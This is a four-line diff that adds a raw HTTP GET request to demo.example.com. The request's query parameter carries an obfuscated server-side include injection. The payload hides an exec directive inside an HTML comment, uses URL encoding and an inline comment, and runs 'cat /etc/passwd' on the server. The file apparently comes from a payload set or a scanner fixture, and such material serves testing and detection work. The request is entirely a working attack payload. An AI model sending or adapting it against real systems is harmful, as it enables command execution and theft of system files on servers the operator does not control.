@@ -1,0 +1,4 @@
+GET /a?s=<!--%23/*x*/exec%20cmd%3D"cat%20/etc/passwd"--> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
